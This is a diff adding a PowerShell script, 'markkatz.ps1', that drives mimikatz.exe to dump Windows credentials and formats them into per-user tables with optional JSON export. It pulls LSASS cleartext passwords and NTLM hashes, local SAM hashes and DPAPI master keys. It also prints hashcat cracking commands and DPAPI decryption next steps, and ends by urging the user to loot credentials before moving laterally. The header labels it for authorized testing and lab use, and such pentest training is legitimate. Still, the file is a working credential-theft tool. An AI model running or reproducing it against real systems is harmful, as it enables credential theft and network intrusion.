@@ -1,0 +1,216 @@
+<#
+    markkatz.ps1  --  credential-dumping wizard, clean output on top of real mimikatz.exe
+    Windows sibling of markpeas-win / markprobe. Does NOT reimplement LSASS/SAM/DPAPI
+    extraction -- it drives the real mimikatz.exe engine and reformats its output into
+    readable per-user tables, so you get mimikatz's tested extraction with none of the
+    raw wall-of-text.
+
+        Authorized security testing / OSCP / HTB lab use only.
+
+    Usage:
+        powershell -ep bypass -f markkatz.ps1 -Wizard
+        powershell -ep bypass -f markkatz.ps1 -Module all -MimikatzPath .\mimikatz.exe
+        powershell -ep bypass -f markkatz.ps1 -Module lsass -Json out.json
+        powershell -ep bypass -f markkatz.ps1 -Auto              # non-interactive, runs everything
+#>
+
+[CmdletBinding()]
+param(
+    [string]$MimikatzPath = "",
+    [ValidateSet("lsass", "sam", "dpapi", "all")]
+    [string]$Module = "",
+    [switch]$Wizard,
+    [switch]$Auto,
+    [switch]$Exam,
+    [switch]$NoColor,
+    [string]$Json
+)
+
+$ErrorActionPreference = "SilentlyContinue"
+$ProgressPreference    = "SilentlyContinue"
+
+# ------------------------------------------------------------------ colour ----
+function _c($t, $col) {
+    if ($NoColor) { return $t }
+    $map = @{ red=31; yel=33; grn=32; cyn=36; mag=35; wht=37; dim=90 }
+    "$([char]27)[1;$($map[$col])m$t$([char]27)[0m"
+}
+function RED($t){_c $t 'red'}; function YEL($t){_c $t 'yel'}; function GRN($t){_c $t 'grn'}
+function CYN($t){_c $t 'cyn'}; function MAG($t){_c $t 'mag'}; function DIM($t){_c $t 'dim'}
+function Section($t) {
+    Write-Host ""
+    Write-Host (CYN ("== " + $t + " " + ("=" * [Math]::Max(2, 60 - $t.Length))))
+}
+
+# stdin is a terminal only when running interactively AND not forced with -Auto
+$Interactive = (-not $Auto) -and ([Environment]::UserInteractive) -and (-not [Console]::IsInputRedirected)
+
+# =============================================================== PRECHECKS ====
+Write-Host (MAG "  ==== markkatz :: credential-dump wizard (mimikatz engine) ====")
+
+$isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).`
+    IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
+Write-Host "  user: $env:USERDOMAIN\$env:USERNAME   elevated: $isAdmin"
+if (-not $isAdmin) {
+    Write-Host (YEL "  [!] Not running elevated -- sekurlsa/lsadump need SeDebugPrivilege as local admin.")
+    Write-Host (DIM "      Re-launch from an elevated prompt: Start-Process powershell -Verb runAs")
+}
+
+# Locate mimikatz.exe: explicit path -> same dir as this script -> PATH.
+if (-not $MimikatzPath) {
+    $here = Join-Path (Split-Path -Parent $MyInvocation.MyCommand.Path) "mimikatz.exe"
+    if (Test-Path $here) {
+        $MimikatzPath = $here
+    } else {
+        $onPath = Get-Command mimikatz.exe -ErrorAction SilentlyContinue
+        if ($onPath) { $MimikatzPath = $onPath.Source }
+    }
+}
+if (-not $MimikatzPath -or -not (Test-Path $MimikatzPath)) {
+    Write-Host (RED "  [x] mimikatz.exe not found.")
+    Write-Host (DIM "      Pass -MimikatzPath <path>, or drop mimikatz.exe next to this script.")
+    exit 1
+}
+Write-Host (DIM "  engine: $MimikatzPath")
+
+# =================================================================== WIZARD ====
+if ($Wizard -or (-not $Module -and $Interactive)) {
+    Write-Host ""
+    Write-Host "  What do you want to pull?"
+    Write-Host "    [1] LSASS logon creds  (sekurlsa::logonpasswords -- live sessions, cleartext if WDigest/SSP cached)"
+    Write-Host "    [2] Local SAM hashes    (lsadump::sam -- needs local admin token)"
+    Write-Host "    [3] DPAPI master keys   (sekurlsa::dpapi -- unlocks saved browser/wifi/RDP creds)"
+    Write-Host "    [4] All of the above"
+    $choice = Read-Host "  Choice [4]"
+    $Module = switch ($choice) {
+        "1" { "lsass" }; "2" { "sam" }; "3" { "dpapi" }; default { "all" }
+    }
+} elseif (-not $Module) {
+    $Module = "all"
+}
+
+# ============================================================= RUN MIMIKATZ ====
+$cmds = New-Object System.Collections.Generic.List[string]
+$cmds.Add("privilege::debug")
+if ($Module -in @("lsass", "all")) { $cmds.Add("sekurlsa::logonpasswords") }
+if ($Module -in @("sam", "all"))   { $cmds.Add("lsadump::sam") }
+if ($Module -in @("dpapi", "all")) { $cmds.Add("sekurlsa::dpapi") }
+$cmds.Add("exit")
+
+Section "Running mimikatz ($Module)"
+Write-Host (DIM "  $($cmds -join ' | ')")
+$args = $cmds | ForEach-Object { "`"$_`"" }
+$raw = & $MimikatzPath $args 2>$null | Out-String
+if (-not $raw) {
+    Write-Host (RED "  [x] mimikatz produced no output -- check the path/architecture (x86 vs x64) and elevation.")
+    exit 1
+}
+
+# ================================================================== PARSING ====
+function Get-Field($block, $name) {
+    $m = [regex]::Match($block, "$name\s*[:=]\s*(.+)")
+    if ($m.Success) { return $m.Groups[1].Value.Trim() }
+    return $null
+}
+
+$results = [ordered]@{ lsass = @(); sam = @(); dpapi = @() }
+
+# --- sekurlsa::logonpasswords: split on each "Authentication Id :" block ------
+if ($Module -in @("lsass", "all")) {
+    $blocks = [regex]::Split($raw, "(?=Authentication Id\s*:)")
+    foreach ($b in $blocks) {
+        if ($b -notmatch "Authentication Id\s*:") { continue }
+        $user = Get-Field $b "User Name"
+        $dom  = Get-Field $b "Domain"
+        if (-not $user -or $user -in @("(null)", "")) { continue }
+        if ($user -match "^(DWM-|UMFD-)") { continue }   # noise: window-manager / font-driver sessions
+
+        $ntlm = [regex]::Match($b, "\*\s*NTLM\s*:\s*([0-9a-fA-F]{32})")
+        $sha1 = [regex]::Match($b, "\*\s*SHA1\s*:\s*([0-9a-fA-F]{40})")
+        $passMatches = [regex]::Matches($b, "\*\s*Password\s*:\s*(.+)") |
+            Where-Object { $_.Groups[1].Value.Trim() -notin @("", "(null)") }
+        $cleartext = if ($passMatches.Count -gt 0) { $passMatches[0].Groups[1].Value.Trim() } else { $null }
+
+        $results.lsass += [pscustomobject]@{
+            User = $user; Domain = $dom
+            NTLM = $(if ($ntlm.Success) { $ntlm.Groups[1].Value } else { $null })
+            SHA1 = $(if ($sha1.Success) { $sha1.Groups[1].Value } else { $null })
+            Cleartext = $cleartext
+        }
+    }
+    # de-dupe: same user/domain shows up once per logon session
+    $results.lsass = $results.lsass | Sort-Object User, Domain, NTLM, Cleartext -Unique
+}
+
+# --- lsadump::sam: RID / User / Hash NTLM lines -------------------------------
+if ($Module -in @("sam", "all")) {
+    $samMatches = [regex]::Matches($raw, "RID\s*:\s*\S+\s*\((\d+)\)\s*[\r\n]+User\s*:\s*(\S+)[\s\S]*?Hash NTLM\s*:\s*([0-9a-fA-F]{32})")
+    foreach ($m in $samMatches) {
+        $results.sam += [pscustomobject]@{
+            RID = $m.Groups[1].Value; User = $m.Groups[2].Value; NTLM = $m.Groups[3].Value
+        }
+    }
+}
+
+# --- sekurlsa::dpapi: per-masterkey GUID + sha1(key) --------------------------
+if ($Module -in @("dpapi", "all")) {
+    $dpMatches = [regex]::Matches($raw, "GUID\s*:\s*\{?([0-9a-fA-F-]{36})\}?[\s\S]*?Sha1\(key\)\s*:\s*([0-9a-fA-F]{40})")
+    foreach ($m in $dpMatches) {
+        $results.dpapi += [pscustomobject]@{ GUID = $m.Groups[1].Value; Sha1Key = $m.Groups[2].Value }
+    }
+    $results.dpapi = $results.dpapi | Sort-Object GUID, Sha1Key -Unique
+}
+
+# ================================================================== OUTPUT =====
+$totalHits = $results.lsass.Count + $results.sam.Count + $results.dpapi.Count
+
+if ($results.lsass.Count -gt 0) {
+    Section "LSASS Logon Credentials"
+    foreach ($r in $results.lsass) {
+        $who = GRN "$($r.Domain)\$($r.User)"
+        Write-Host "  $who"
+        if ($r.Cleartext) { Write-Host "    $(RED 'cleartext') : $($r.Cleartext)" }
+        if ($r.NTLM)      { Write-Host "    ntlm      : $($r.NTLM)" }
+        if ($r.SHA1 -and -not $Exam) { Write-Host "    $(DIM "sha1      : $($r.SHA1)")" }
+        if (-not $r.Cleartext -and -not $r.NTLM) { Write-Host "    $(DIM '(no usable secret in this session)')" }
+    }
+} elseif ($Module -in @("lsass", "all")) {
+    Write-Host (DIM "  No LSASS credentials recovered (no cached logons, or not elevated/SeDebug).")
+}
+
+if ($results.sam.Count -gt 0) {
+    Section "Local SAM Hashes"
+    foreach ($r in $results.sam) {
+        Write-Host "  $(GRN $r.User)  (RID $($r.RID))"
+        Write-Host "    ntlm      : $($r.NTLM)"
+        Write-Host "    $(DIM "crack     : hashcat -m 1000 $($r.NTLM) rockyou.txt")"
+    }
+} elseif ($Module -in @("sam", "all")) {
+    Write-Host (DIM "  No SAM hashes recovered (needs local Administrator token).")
+}
+
+if ($results.dpapi.Count -gt 0) {
+    Section "DPAPI Master Keys"
+    foreach ($r in $results.dpapi) {
+        Write-Host "  guid: $($r.GUID)"
+        Write-Host "    sha1(key) : $($r.Sha1Key)"
+        Write-Host "    $(DIM "next: dpapi::cred /in:<blob> /masterkey:<key>  (decrypt saved browser/wifi/RDP creds)")"
+    }
+} elseif ($Module -in @("dpapi", "all")) {
+    Write-Host (DIM "  No DPAPI master keys recovered from memory.")
+}
+
+Section "Summary"
+Write-Host "  $totalHits credential item(s) recovered across $Module."
+if ($totalHits -eq 0) {
+    Write-Host (DIM "  Raw mimikatz output follows in case parsing missed a non-standard format:")
+    Write-Host (DIM ($raw -split "`n" | Select-Object -First 30 | Out-String))
+}
+
+if ($Json) {
+    $results | ConvertTo-Json -Depth 4 | Out-File -Encoding utf8 $Json
+    Write-Host (DIM "  wrote $Json")
+}
+
+Write-Host ""
+Write-Host (DIM "  markkatz done. Loot every cleartext/NTLM before you move laterally.")
